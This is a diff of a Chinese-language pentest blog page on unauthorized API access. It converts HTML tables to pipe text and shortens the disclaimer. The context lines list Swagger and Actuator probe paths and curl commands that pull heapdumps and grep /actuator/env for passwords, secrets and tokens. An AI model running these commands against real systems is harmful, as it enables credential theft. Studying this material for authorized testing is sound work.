@@ -30,7 +30,7 @@
 <meta property="og:description" content="版本：v1.0 | 最后更新：2026-07-08适用场景：渗透测试 &#x2F; SRC 挖掘 &#x2F; 红蓝对抗 &#x2F; 安全加固">
 <meta property="og:locale" content="zh_CN">
 <meta property="article:published_time" content="2026-07-09T01:00:00.000Z">
-<meta property="article:modified_time" content="2026-12-07T05:47:32.346Z">
+<meta property="article:modified_time" content="2026-12-11T11:14:58.555Z">
 <meta property="article:author" content="Xioku">
 <meta property="article:tag" content="API">
 <meta property="article:tag" content="未授权">
@@ -270,7 +270,7 @@
                   <i class="far fa-calendar-check"></i>
                 </span>
                 <span class="post-meta-item-text">更新于</span>
-                <time title="修改时间：2026-12-07 13:47:32" itemprop="dateModified" datetime="2026-12-07T13:47:32+08:00">2026-12-07</time>
+                <time title="修改时间：2026-12-11 19:14:58" itemprop="dateModified" datetime="2026-12-11T19:14:58+08:00">2026-12-11</time>
               </span>
             <span class="post-meta-item">
               <span class="post-meta-item-icon">
@@ -392,164 +392,7 @@
 <h3 id="1-3-漏洞危害"><a href="#1-3-漏洞危害" class="headerlink" title="1.3 漏洞危害"></a>1.3 漏洞危害</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">信息泄露 → 数据库配置 / 用户数据 / 业务敏感数据</span><br><span class="line">权限提升 → 普通用户 → 管理员</span><br><span class="line">越权操作 → 修改他人数据 / 删除他人资源</span><br><span class="line">代码执行 → 通过文件上传 / 反序列化 / 命令注入直接 Getshell</span><br><span class="line">横向移动 → 通过 SSRF 探测内网 / 通过泄露的凭证横向扩展</span><br></pre></td></tr></table></figure>
 
 <hr>
-<h2 id="二、漏洞分类总览"><a href="#二、漏洞分类总览" class="headerlink" title="二、漏洞分类总览"></a>二、漏洞分类总览</h2><table>
-<thead>
-<tr>
-<th align="left">分类</th>
-<th align="left">漏洞类型</th>
-<th align="center">风险等级</th>
-<th align="center">攻击复杂度</th>
-<th align="left">常见场景</th>
-</tr>
-</thead>
-<tbody><tr>
-<td align="left"><strong>Web API 框架</strong></td>
-<td align="left">Swagger 文档泄露</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">极低</td>
-<td align="left">Spring Boot &#x2F; ASP.NET 项目</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">Spring Boot Actuator 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">极低</td>
-<td align="left">Spring Boot 项目</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">Druid 监控未授权</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">极低</td>
-<td align="left">Java 项目（阿里巴巴）</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">GraphQL 自省查询泄露</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">GraphQL 接口</td>
-</tr>
-<tr>
-<td align="left"><strong>中间件&#x2F;服务</strong></td>
-<td align="left">Redis 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">缓存服务</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">MongoDB 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">数据库服务</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">Elasticsearch 未授权</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">搜索引擎</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">Docker Remote API 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">容器服务</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">Jenkins 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">CI&#x2F;CD 服务</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">Hadoop YARN 未授权</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">大数据平台</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">Zookeeper 未授权</td>
-<td align="center">⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">分布式协调</td>
-</tr>
-<tr>
-<td align="left"><strong>CMS&#x2F;应用</strong></td>
-<td align="left">Joomla API 未授权 (CVE-2023-23752)</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">Joomla CMS</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">WordPress API 用户泄露</td>
-<td align="center">⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">WordPress 站点</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">ThinkPHP API 未授权</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">ThinkPHP 应用</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">通达OA API 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">办公系统</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">致远OA API 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">办公系统</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">用友NC API 未授权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">ERP 系统</td>
-</tr>
-<tr>
-<td align="left"><strong>业务逻辑层</strong></td>
-<td align="left">水平越权（IDOR）</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">低</td>
-<td align="left">几乎所有业务系统</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">垂直越权</td>
-<td align="center">⭐⭐⭐⭐⭐</td>
-<td align="center">中</td>
-<td align="left">多角色系统</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">JWT 未授权 &#x2F; 伪造</td>
-<td align="center">⭐⭐⭐⭐</td>
-<td align="center">中</td>
-<td align="left">前后端分离架构</td>
-</tr>
-<tr>
-<td align="left"></td>
-<td align="left">接口参数遍历</td>
-<td align="center">⭐⭐⭐</td>
-<td align="center">极低</td>
-<td align="left">列表&#x2F;详情接口</td>
-</tr>
-</tbody></table>
+<h2 id="二、漏洞分类总览"><a href="#二、漏洞分类总览" class="headerlink" title="二、漏洞分类总览"></a>二、漏洞分类总览</h2><p>| 分类 | 漏洞类型 | 风险等级 | 攻击复杂度 | 常见场景 |<br>| <strong>Web API 框架</strong> | Swagger 文档泄露 | ★★★★ | 极低 | Spring Boot &#x2F; ASP.NET 项目 |<br>| | Spring Boot Actuator 未授权 | ★★★★★ | 极低 | Spring Boot 项目 |<br>| | Druid 监控未授权 | ★★★★ | 极低 | Java 项目（阿里巴巴） |<br>| | GraphQL 自省查询泄露 | ★★★★ | 低 | GraphQL 接口 |<br>| <strong>中间件&#x2F;服务</strong> | Redis 未授权 | ★★★★★ | 低 | 缓存服务 |<br>| | MongoDB 未授权 | ★★★★★ | 低 | 数据库服务 |<br>| | Elasticsearch 未授权 | ★★★★ | 低 | 搜索引擎 |<br>| | Docker Remote API 未授权 | ★★★★★ | 低 | 容器服务 |<br>| | Jenkins 未授权 | ★★★★★ | 低 | CI&#x2F;CD 服务 |<br>| | Hadoop YARN 未授权 | ★★★★ | 低 | 大数据平台 |<br>| | Zookeeper 未授权 | ★★★ | 低 | 分布式协调 |<br>| <strong>CMS&#x2F;应用</strong> | Joomla API 未授权 (CVE-2023-23752) | ★★★★ | 低 | Joomla CMS |<br>| | WordPress API 用户泄露 | ★★★ | 低 | WordPress 站点 |<br>| | ThinkPHP API 未授权 | ★★★★ | 低 | ThinkPHP 应用 |<br>| | 通达OA API 未授权 | ★★★★★ | 低 | 办公系统 |<br>| | 致远OA API 未授权 | ★★★★★ | 低 | 办公系统 |<br>| | 用友NC API 未授权 | ★★★★★ | 低 | ERP 系统 |<br>| <strong>业务逻辑层</strong> | 水平越权（IDOR） | ★★★★ | 低 | 几乎所有业务系统 |<br>| | 垂直越权 | ★★★★★ | 中 | 多角色系统 |<br>| | JWT 未授权 &#x2F; 伪造 | ★★★★ | 中 | 前后端分离架构 |<br>| | 接口参数遍历 | ★★★ | 极低 | 列表&#x2F;详情接口 |</p>
 <hr>
 <h2 id="三、Web-API-框架未授权"><a href="#三、Web-API-框架未授权" class="headerlink" title="三、Web API 框架未授权"></a>三、Web API 框架未授权</h2><h3 id="3-1-Swagger-API-文档泄露"><a href="#3-1-Swagger-API-文档泄露" class="headerlink" title="3.1 Swagger API 文档泄露"></a>3.1 Swagger API 文档泄露</h3><p>Swagger 是一个规范和完整的 RESTful API 框架。开发环境中 Swagger 页面被暴露到生产环境，攻击者可通过 Swagger 页面获取<strong>全部 API 接口列表、参数、请求方式</strong>，并可直接在页面上调用接口。</p>
 <h4 id="检测路径"><a href="#检测路径" class="headerlink" title="检测路径"></a>检测路径</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">/swagger-ui.html</span><br><span class="line">/swagger-ui.html#/</span><br><span class="line">/swagger-ui/index.html</span><br><span class="line">/swagger-resources</span><br><span class="line">/v2/api-docs</span><br><span class="line">/v3/api-docs</span><br><span class="line">/swagger/v1/swagger.json</span><br><span class="line">/api/swagger</span><br><span class="line">/api-docs</span><br><span class="line">/api/doc</span><br><span class="line">/swagger</span><br></pre></td></tr></table></figure>
@@ -568,50 +411,7 @@
 <h3 id="3-2-Spring-Boot-Actuator-未授权"><a href="#3-2-Spring-Boot-Actuator-未授权" class="headerlink" title="3.2 Spring Boot Actuator 未授权"></a>3.2 Spring Boot Actuator 未授权</h3><p>Spring Boot Actuator 提供了生产级别的应用监控功能。如果未配置访问控制，攻击者可通过 Actuator 端点获取大量敏感信息。</p>
 <h4 id="检测路径-1"><a href="#检测路径-1" class="headerlink" title="检测路径"></a>检测路径</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">/actuator</span><br><span class="line">/actuator/health</span><br><span class="line">/actuator/info</span><br><span class="line">/actuator/env          → 环境变量（含数据库密码、API密钥）</span><br><span class="line">/actuator/configprops  → 配置属性（含敏感配置）</span><br><span class="line">/actuator/mappings     → 全量接口映射</span><br><span class="line">/actuator/beans        → Spring Bean 信息</span><br><span class="line">/actuator/heapdump     → 堆内存转储（可下载分析）</span><br><span class="line">/actuator/threaddump   → 线程信息</span><br><span class="line">/actuator/loggers      → 日志级别控制</span><br><span class="line">/actuator/httptrace    → HTTP 请求追踪</span><br><span class="line">/actuator/metrics      → 指标监控</span><br><span class="line">/actuator/scheduledtasks → 定时任务</span><br><span class="line">/actuator/shutdown     → 关闭应用（POST）</span><br><span class="line">/actuator/gateway      → Spring Cloud Gateway 路由</span><br></pre></td></tr></table></figure>
 
-<h4 id="危害等级（由高到低）"><a href="#危害等级（由高到低）" class="headerlink" title="危害等级（由高到低）"></a>危害等级（由高到低）</h4><table>
-<thead>
-<tr>
-<th align="left">端点</th>
-<th align="left">危害</th>
-<th align="left">说明</th>
-</tr>
-</thead>
-<tbody><tr>
-<td align="left"><code>/actuator/env</code></td>
-<td align="left">⭐⭐⭐⭐⭐</td>
-<td align="left">泄露数据库密码、Redis 密码、密钥、API Token</td>
-</tr>
-<tr>
-<td align="left"><code>/actuator/heapdump</code></td>
-<td align="left">⭐⭐⭐⭐⭐</td>
-<td align="left">下载堆内存 → 分析出所有运行时的密码和密钥</td>
-</tr>
-<tr>
-<td align="left"><code>/actuator/configprops</code></td>
-<td align="left">⭐⭐⭐⭐</td>
-<td align="left">泄露配置中的敏感信息</td>
-</tr>
-<tr>
-<td align="left"><code>/actuator/mappings</code></td>
-<td align="left">⭐⭐⭐⭐</td>
-<td align="left">全量 API 接口路径（辅助挖掘更多漏洞）</td>
-</tr>
-<tr>
-<td align="left"><code>/actuator/gateway</code></td>
-<td align="left">⭐⭐⭐⭐</td>
-<td align="left">Spring Cloud Gateway 路由信息</td>
-</tr>
-<tr>
-<td align="left"><code>/actuator/loggers</code></td>
-<td align="left">⭐⭐⭐</td>
-<td align="left">修改日志级别为 DEBUG，获取更多信息</td>
-</tr>
-<tr>
-<td align="left"><code>/actuator/shutdown</code></td>
-<td align="left">⭐⭐⭐</td>
-<td align="left">拒绝服务</td>
-</tr>
-</tbody></table>
+<h4 id="危害等级（由高到低）"><a href="#危害等级（由高到低）" class="headerlink" title="危害等级（由高到低）"></a>危害等级（由高到低）</h4><p>| 端点 | 危害 | 说明 |<br>| <code>/actuator/env</code> | ★★★★★ | 泄露数据库密码、Redis 密码、密钥、API Token |<br>| <code>/actuator/heapdump</code> | ★★★★★ | 下载堆内存 → 分析出所有运行时的密码和密钥 |<br>| <code>/actuator/configprops</code> | ★★★★ | 泄露配置中的敏感信息 |<br>| <code>/actuator/mappings</code> | ★★★★ | 全量 API 接口路径（辅助挖掘更多漏洞） |<br>| <code>/actuator/gateway</code> | ★★★★ | Spring Cloud Gateway 路由信息 |<br>| <code>/actuator/loggers</code> | ★★★ | 修改日志级别为 DEBUG，获取更多信息 |<br>| <code>/actuator/shutdown</code> | ★★★ | 拒绝服务 |</p>
 <h4 id="检测-PoC：Heapdump-泄露"><a href="#检测-PoC：Heapdump-泄露" class="headerlink" title="检测 PoC：Heapdump 泄露"></a>检测 PoC：Heapdump 泄露</h4><figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 1. 下载 heapdump 文件</span></span><br><span class="line"><span class="built_in">curl</span> <span class="literal">-o</span> heapdump.bin <span class="string">&quot;http://target.com/actuator/heapdump&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. 使用 Eclipse MAT 分析，或使用命令行工具提取密码</span></span><br><span class="line"><span class="comment"># 安装 MAT 后：mat -console -application org.eclipse.mat.ui.hprof.browser heapdump.bin</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3. 使用 jhat 快速分析</span></span><br><span class="line">jhat heapdump.bin</span><br><span class="line"><span class="comment"># 访问 http://localhost:7000/</span></span><br></pre></td></tr></table></figure>
 
 <h4 id="检测-PoC：Env-端点泄露"><a href="#检测-PoC：Env-端点泄露" class="headerlink" title="检测 PoC：Env 端点泄露"></a>检测 PoC：Env 端点泄露</h4><figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 获取环境变量中的数据库密码</span></span><br><span class="line"><span class="built_in">curl</span> <span class="string">&quot;http://target.com/actuator/env&quot;</span> | <span class="built_in">Select-String</span> <span class="literal">-Pattern</span> <span class="string">&quot;password|secret|key|token|jdbc|redis&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 获取具体配置项的值</span></span><br><span class="line"><span class="built_in">curl</span> <span class="string">&quot;http://target.com/actuator/env/spring.datasource.password&quot;</span></span><br></pre></td></tr></table></figure>
@@ -1046,7 +846,7 @@
 </ul>
 <hr>
 <blockquote>
-<p><strong>免责声明</strong>：本文档仅供安全研究和授权测试使用。未经授权的 API 未授权访问检测可能构成违法行为，请严格遵守《网络安全法》及相关法律法规。所有测试行为必须在获得合法授权的前提下进行。</p>
+<p>仅用于安全研究和授权测试，测试前请确认已获得授权。</p>
 </blockquote>
 
     </div>
